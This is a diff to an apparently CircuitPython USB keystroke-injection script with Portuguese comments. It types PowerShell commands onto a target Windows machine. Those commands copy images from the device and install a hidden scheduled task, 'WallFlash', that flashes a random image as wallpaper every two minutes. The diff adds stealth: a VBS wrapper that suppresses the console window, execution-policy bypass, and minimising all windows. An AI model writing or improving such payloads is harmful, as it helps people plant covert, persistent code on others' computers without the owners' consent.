@@ -17,9 +17,11 @@ time.sleep(0.6)
 layout.write("powershell\n")
 time.sleep(1.5)
 
-# installer: escreve linha por linha (here-string) e agenda a cada 2 min
+# installer: grava wpflash.ps1 (minimiza+troca+restaura+devolve janelas),
+# cria o wrapper VBS (sem flash) e agenda a cada 2 min
 linhas = [
     '$dir="$env:APPDATA\\wpflash"; New-Item -ItemType Directory -Force -Path $dir | Out-Null',
+    '$ps1="$dir\\wpflash.ps1"; $vbs="$dir\\wpflash.vbs"',
     '$src=(Get-Volume -FileSystemLabel CIRCUITPY).DriveLetter; if($src){ Copy-Item "$($src):\\imgs\\*" $dir -Force }',
     "@'",
     'Add-Type @"',
@@ -29,9 +31,10 @@ linhas = [
     "$key='HKCU:\\Control Panel\\Desktop'",
     '$orig=(Get-ItemProperty $key -Name WallPaper).WallPaper',
     '$imgs=Get-ChildItem "$env:APPDATA\\wpflash\\*" -Include *.jpg,*.jpeg,*.png,*.bmp',
-    'if($imgs){ $pick=($imgs|Get-Random).FullName; [WP]::SystemParametersInfo(0x0014,0,$pick,0x03); Start-Sleep -Seconds 5; [WP]::SystemParametersInfo(0x0014,0,$orig,0x03) }',
-    "'@ | Set-Content \"$dir\\wpflash.ps1\"",
-    '$a=New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-WindowStyle Hidden -ExecutionPolicy Bypass -File `"$dir\\wpflash.ps1`""',
+    'if($imgs){ $pick=($imgs|Get-Random).FullName; $s=New-Object -ComObject Shell.Application; $s.MinimizeAll(); [WP]::SystemParametersInfo(0x0014,0,$pick,0x03); Start-Sleep -Seconds 5; [WP]::SystemParametersInfo(0x0014,0,$orig,0x03); $s.UndoMinimizeALL() }',
+    "'@ | Set-Content $ps1",
+    'Set-Content $vbs (\'CreateObject("WScript.Shell").Run "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File ""\' + $ps1 + \'""", 0, False\')',
+    '$a=New-ScheduledTaskAction -Execute "wscript.exe" -Argument (\'"\' + $vbs + \'"\')',
     '$t=New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 2)',
     'Register-ScheduledTask -TaskName "WallFlash" -Action $a -Trigger $t -Force',
 ]
